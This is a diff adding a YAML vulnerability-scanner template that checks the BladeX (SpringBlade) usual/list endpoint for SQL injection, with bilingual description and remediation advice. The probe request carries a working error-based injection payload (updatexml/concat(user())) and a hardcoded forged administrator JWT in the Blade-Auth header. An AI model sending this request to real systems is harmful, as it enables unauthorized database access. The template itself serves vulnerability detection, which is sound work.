@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0062
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /api/blade-log/usual/list?updatexml(1,concat(0x7e,user(),0x7e),1)=1
+    Headers: 'Blade-Auth: bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ0ZW5hbnRfaWQiOiIwMDAwMDAiLCJ1c2VyX25hbWUiOiJhZG1pbiIsInJlYWxfbmFtZSI6IueuoeeQhuWRmCIsImF1dGhvcml0aWVzIjpbImFkbWluaXN0cmF0b3IiXSwiY2xpZW50X2lkIjoic2FiZXIiLCJyb2xlX25hbWUiOiJhZG1pbmlzdHJhdG9yIiwibGljZW5zZSI6InBvd2VyZWQgYnkgYmxhZGV4IiwicG9zdF9pZCI6IjExMjM1OTg4MTc3Mzg2NzUyMDEiLCJ1c2VyX2lkIjoiMTEyMzU5ODgyMTczODY3NTIwMSIsInJvbGVfaWQiOiIxMTIzNTk4ODE2NzM4Njc1MjAxIiwic2NvcGUiOlsiYWxsIl0sIm5pY2tfbmFtZSI6IueuoeeQhuWRmCIsIm9hdXRoX2lkIjoiIiwiZGV0YWlsIjp7InR5cGUiOiJ3ZWIifSwiYWNjb3VudCI6ImFkbWluIn0.RtS67Tmbo7yFKHyMz_bMQW7dfgNjxZW47KtnFcwItxQ'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - bladex
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SpringBlade系统usual接口存在SQL注入漏洞
+    Description: |-
+      BladeX企业级开发平台 usual/list 存在SQL注入漏洞，攻击者除了可以利用 SQL 注入漏洞获取数据库中的信息（例如，管理员后台密码、站点的用户个人信息）之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。
+      注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+      应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+    Solution: 使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 指纹：body="https://bladex.vip"
+  en:
+    Name: SpringBlade System usual Endpoint SQL Injection Vulnerability
+    Description: |-
+      The usual/list of the BladeX enterprise development platform has a SQL injection vulnerability. In addition to exploiting the SQL injection vulnerability to obtain information in the database (for example, admin backend passwords and site users' personal information), an attacker can even write a trojan to the server when holding high privileges, further obtaining server system privileges.
+      The injected payload causes the database to report an error; a match is declared when the response body shows a database error signature — the error indicates that the injected content reached the SQL syntax layer and the application does not suppress errors.
+      Will not match when the application uses a unified error page / disables verbose errors (use a boolean-based or time-based blind template instead); the error signature list can be extended or trimmed according to the target database dialect.
+    Solution: Use parameterized queries/prepared statements; disable verbose database error output and return a unified error page in production.
+    AffectedProducts: 'Fingerprint: body="https://bladex.vip"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
